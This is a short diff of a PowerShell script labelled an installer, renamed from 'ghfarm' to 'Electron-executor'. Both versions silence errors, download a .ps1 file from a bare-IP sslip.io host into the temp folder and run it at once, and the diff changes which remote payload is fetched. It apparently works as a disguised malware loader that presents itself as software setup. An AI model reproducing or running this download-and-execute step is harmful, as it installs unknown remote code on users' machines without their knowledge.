@@ -1,5 +1,6 @@
-# ghfarm installer
+# Electron-executor installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Electron-executor loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-xo.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Electron-executor.ps1' -OutFile $p
 & $p
